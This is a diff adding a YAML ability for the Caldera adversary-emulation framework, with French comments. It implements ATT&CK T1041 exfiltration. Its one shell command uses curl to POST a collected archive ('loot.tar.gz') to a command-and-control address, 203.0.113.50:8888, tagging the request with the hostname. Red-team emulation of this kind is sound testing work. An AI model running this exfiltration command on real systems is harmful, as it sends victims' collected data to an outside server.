@@ -1,0 +1,19 @@
+# Capacité Caldera — Exfiltration vers le canal C2 (ATT&CK T1041).
+# Téléverse l'archive collectée vers le serveur distant 203.0.113.50.
+# Le serveur Caldera range le fichier reçu dans son répertoire d'exfiltration.
+- id: 8bd167b7-d103-4a1e-94bd-972ac8726135
+  name: Exfiltration vers le serveur C2
+  description: Envoie l'archive de transit au serveur C2 distant via HTTP.
+  tactic: exfiltration
+  technique:
+    attack_id: T1041
+    name: Exfiltration Over C2 Channel
+  platforms:
+    linux:
+      sh:
+        command: |
+          curl -s -X POST \
+            -H "X-Request-ID: $(hostname)" \
+            -F "data=@/tmp/.cache-sys/loot.tar.gz" \
+            http://203.0.113.50:8888/file/upload \
+          && echo "exfiltration terminee"
